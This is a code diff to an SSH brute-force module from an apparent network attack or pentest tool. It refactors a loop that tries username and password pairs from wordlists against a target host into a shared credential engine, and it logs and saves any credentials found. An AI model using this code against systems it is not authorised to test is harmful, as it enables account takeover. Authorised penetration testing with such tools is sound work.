@@ -4,6 +4,7 @@ ssh_connector.py - This script performs a brute force attack on SSH services (po
 
 import os
 import time
+import threading
 import paramiko
 import socket
 import logging
@@ -12,6 +13,7 @@ from rich.progress import Progress, BarColumn, TextColumn, SpinnerColumn
 from shared import SharedData
 from logger import Logger
 from actions.connector_utils import CredentialChecker
+from actions.credential_engine import load_active_wordlists, run_credential_attempts
 
 # Configure the logger
 logger = Logger(name="ssh_connector.py", level=logging.DEBUG)
@@ -91,8 +93,8 @@ class SSHConnector:
         # when an attack action actually runs (saves ~44 MB RSS; measured 111MB->67MB startup on this box).
         self.scan = None
 
-        self.users = open(shared_data.usersfile, "r").read().splitlines()
-        self.passwords = open(shared_data.passwordsfile, "r").read().splitlines()
+        self.users, self.passwords = load_active_wordlists(shared_data)
+        self.lock = threading.RLock()
 
         self.sshfile = shared_data.sshfile
         if not os.path.exists(self.sshfile):
@@ -193,42 +195,39 @@ class SSHConnector:
         mac_address = ip_rows['MAC Address'].values[0]
         hostname = ip_rows['Hostnames'].values[0]
 
-        # Build credential list
-        cred_list = [(user, password) for user in self.users for password in self.passwords]
-        total_tasks = len(cred_list)
-        success = False
+        # Pick up the active wordlist selection on every run (no restart needed).
+        self.users, self.passwords = load_active_wordlists(self.shared_data)
 
-        with Progress(SpinnerColumn(), TextColumn("[progress.description]{task.description}"), BarColumn(), TextColumn("[progress.percentage]{task.percentage:>3.0f}%")) as progress:
-            task_id = progress.add_task("[cyan]Bruteforcing SSH...", total=total_tasks)
+        def on_success(user, password, detail):
+            entry = [mac_address, adresse_ip, hostname, user, password, port]
+            with self.lock:
+                self.results.append(entry)
+                self._pending_results.append(entry)
+                logger.success(
+                    f"Found SSH credentials -> IP: {adresse_ip} | User: {user} | Password: {password}"
+                )
+                self.save_results()
+                self.removeduplicates()
 
-            for i, (user, password) in enumerate(cred_list):
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce.")
-                    break
-
-                # Cooldown between attempts to avoid overwhelming SSH daemon
-                if i > 0:
-                    time.sleep(1)
-
-                if self.ssh_connect(adresse_ip, user, password):
-                    entry = [mac_address, adresse_ip, hostname, user, password, port]
-                    self.results.append(entry)
-                    self._pending_results.append(entry)
-                    logger.success(
-                        f"Found SSH credentials -> IP: {adresse_ip} | User: {user} | Password: {password}"
-                    )
-                    self.save_results()
-                    success = True
-                    progress.update(task_id, completed=total_tasks)
-                    break
-
-                progress.update(task_id, advance=1)
+        result = run_credential_attempts(
+            self.shared_data,
+            "ssh",
+            adresse_ip,
+            self.users,
+            self.passwords,
+            lambda user, password: self.ssh_connect(adresse_ip, user, password),
+            on_success=on_success,
+            stop_on_first_success=True,
+            log=logger,
+        )
 
         # Final flush/dedup after completion
-        self.save_results()
-        self.removeduplicates()
+        with self.lock:
+            self.save_results()
+            self.removeduplicates()
+            results = list(self.results)
 
-        return success, list(self.results)
+        return bool(result.get("success")), results
 
     def save_results(self):
         """Persist pending successful connection attempts to disk."""
